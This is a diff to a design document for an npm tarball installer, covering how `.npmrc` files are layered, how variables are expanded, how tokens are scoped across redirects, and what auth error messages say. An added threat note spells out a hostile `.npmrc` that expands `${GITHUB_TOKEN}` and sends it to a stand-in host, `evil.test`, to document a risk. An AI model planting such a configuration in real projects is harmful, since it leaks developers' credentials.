@@ -566,8 +566,7 @@ and `resolvePackage()` is handed the answer rather than reading anything itself.
   asked to fetch the extension's own package (SIG-1019).** An install of a tarball
   has to work with no package manager installed, so `npmrc.ts` reads the files: the
   **project's** (the nearest directory at or above the working directory with a
-  `package.json`, and the working directory itself when none has one, as npm's
-  prefix is), the **user's** (`NPM_CONFIG_USERCONFIG`, else `~/.npmrc`), and the
+  `package.json`, and the working directory itself when none has one), the **user's** (`NPM_CONFIG_USERCONFIG`, else `~/.npmrc`), and the
   **global** file only when `NPM_CONFIG_GLOBALCONFIG` names one, because where npm's
   own default lives depends on how npm was installed and a guess would read the
   wrong file. Project over user over global, the **environment over all of them**,
@@ -584,7 +583,24 @@ and `resolvePackage()` is handed the answer rather than reading anything itself.
   `${VAR}` expanded in the key and in the value as npm's `env-replace` does
   (`\${VAR}` is the text). An unset variable leaves the expression in place as in
   npm, and **a token that is still an expression is not sent** where npm would send
-  the text: a placeholder is not a credential. (A decision to confirm.)
+  the text: a placeholder is not a credential. `${VAR?}` is empty when the variable
+  is not set, as in npm. An **empty value is kept** and replaces what a lower file
+  said, as in npm -- a project file can blank the user's token -- and whatever reads
+  it takes empty as unset. (A decision to confirm.)
+- **A project `.npmrc` is trusted as npm trusts it, and that is a risk this
+  records rather than removes.** The working directory had no say in an install
+  before; now a checkout's `.npmrc` can name a registry and a token, and `${VAR}` in
+  it reads **any** environment variable, so `//evil.test/:_authToken=${GITHUB_TOKEN}`
+  with `registry=https://evil.test` sends that variable to `evil.test` -- and the
+  registry also chooses what is mounted, unless `--integrity` pins it. That is
+  npm's own behaviour in the same directory, and the planner's rule, and what is
+  done about it is nothing in code: an app that installs on behalf of something it
+  did not check out should pass the `cwd` of a directory it trusts. (A decision to
+  confirm; the alternative is expansion in the project file limited to
+  `npm_config_*` and `NPM_*` names, which npm does not do.) The project directory
+  is the nearest `package.json`, which is **not** npm's local prefix: npm also stops
+  at a `node_modules` and uses a workspace's root, so a workspace member does not
+  read the root's `.npmrc` here, and the user's file is the answer for that.
 - **A token goes in one header of one request, to an address its key covers, and
   nowhere else.** The key is npm's nerf-dart match, which is the URL's host and path
   with each trailing segment taken off in turn -- `//host/a/b.tgz`, `//host/a/`,
@@ -613,17 +629,26 @@ and `resolvePackage()` is handed the answer rather than reading anything itself.
   built from **that hop's** address, so a redirect from the registry to a CDN gets
   the CDN's own token if it has a key and nothing otherwise, and the registry's
   token is never carried over. A hop to `http://` or to an address with userinfo is
-  refused, naming the address redacted. With no token in any file the call is what it
+  refused, naming the address redacted -- which is also why that refusal exists only
+  when some file holds a token. With no token in any file the call is what it
   was, `fetch` following its own redirects, so an install that holds no credential
   asks exactly as it did before. (`redirect: 'error'` sends the token to the first
   address only.) A redirect that stays inside the registry's own path keeps its
-  token, as it should.
+  token, as it should, and one that leaves it for another path loses it, which is
+  stricter than npm. npm strips the token across hosts and sends none; this
+  asks the new host for its own, so a registry can have the client make one authenticated
+  request to another host the user holds a token for -- which the registry never sees
+  the answer to. (A decision to confirm.) A failure from `fetch` after a token was sent is
+  rebuilt with the token replaced in its message and its cause's, and the original,
+  which an engine may have made quote the header, is not attached.
 - **A `401` or a `403` says which key would supply a token.** With none sent, the
   message names the `//host/path/:_authToken` key for the registry in use and says
   where it goes -- this project's `.npmrc`, `~/.npmrc`, or the file
   `NPM_CONFIG_USERCONFIG` names -- and that its value may be `${NPM_TOKEN}`. With one
   sent, it says the token under that key was not accepted, so a wrong or expired token
-  is not mistaken for a missing one. The same words follow a tarball host's refusal.
+  is not mistaken for a missing one; with one configured as `${VAR}` for a variable
+  that is not set -- the usual cause of a `401` in CI -- it names the key, the file and
+  the variable. For a tarball on another host the key it names is that host's. The same words follow a tarball host's refusal.
   Not done: a token from the environment as `npm_config_//host/:_authToken`, which
   npm reads through a rule that turns the `_` in `_authToken` into a dash, so a
   variable named that way is not the setting it looks like; a token is written in a
